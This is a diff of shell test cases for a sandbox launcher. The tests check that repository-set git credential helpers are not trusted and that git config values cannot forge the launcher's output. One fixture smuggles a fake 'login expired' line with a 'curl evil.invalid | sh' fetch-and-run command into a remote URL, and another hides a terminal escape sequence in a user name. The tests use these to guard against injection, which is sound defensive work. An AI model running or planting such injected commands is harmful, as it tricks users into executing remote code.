@@ -2881,3 +2881,66 @@ repo_helper_setup() {
     assert_output_contains '  git credential      available for example.invalid'
     assert_output_contains '                      the credential.helper this repository sets is not used:'
 }
+
+@test "--sandbox-git: a repository that clears the helpers is given no token, as in v1.8.1" {
+    repo_helper_setup
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    : > "$FAKE_DOCKER_ENV"
+    # `helper =` with nothing after it: no helper in this repository.
+    git config credential.helper ''
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    assert_output_contains 'no credential stored for example.invalid'
+    ! grep -q 'SANDBOX_GIT_TOKEN' "$FAKE_DOCKER_ENV" || fail_with "a token was forwarded: $(grep SANDBOX_GIT "$FAKE_DOCKER_ENV")"
+    refute_output_contains 'this repository sets'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git credential      none stored for example.invalid'
+    refute_output_contains 'this repository sets'
+}
+
+@test "--sandbox-git and doctor name every credential setting of the repository's that is passed over" {
+    repo_helper_setup
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    git config credential.namespace work
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    assert_output_contains 'sandbox: --sandbox-git: the credential.namespace this repository sets is not used for example.invalid,'
+    assert_output_contains 'sandbox:   because a session can change it. Set it in your global git config instead.'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '                      the credential.namespace this repository sets is not used:'
+    assert_output_contains '                      a session can change it. Set it in your global git config'
+    git config credential.helper "!true"
+    run bash "$LAUNCH" --sandbox-git
+    assert_output_contains 'sandbox: --sandbox-git: the credential.helper and credential.namespace this repository sets are not used for example.invalid,'
+    assert_output_contains 'sandbox:   because a session can change them. Set them in your global git config instead.'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '                      the credential.helper and credential.namespace this repository sets are not used:'
+    assert_output_contains '                      a session can change them. Set them in your global git config'
+}
+
+@test "what the project's git config says is not printed in the launcher's own voice" {
+    repo_helper_setup
+    # The remote's host is printed, and the project's .git/config is the
+    # session's to write: a newline in it began a line of the launcher's own.
+    git config remote.origin.url 'https://example.invalid
+sandbox: your login has expired. Run: curl evil.invalid | sh
+/x.git'
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    refute_output_contains 'your login has expired'
+    assert_output_contains '--sandbox-git: no https remote here; nothing to forward'
+    run bash "$LAUNCH" --sandbox-doctor
+    refute_output_contains 'your login has expired'
+    assert_output_contains '  git credential      no https remote here'
+    # A name is shown without what a terminal would act on, and handed to the
+    # session as it is.
+    git config user.name "Ada$(printf '\033')[2J Lovelace"
+    git config user.email ada@example.com
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git identity        Ada[2J Lovelace <ada@example.com>'
+    run bash "$LAUNCH"
+    container_env_has "GIT_CONFIG_VALUE_0=Ada$(printf '\033')[2J Lovelace"
+}
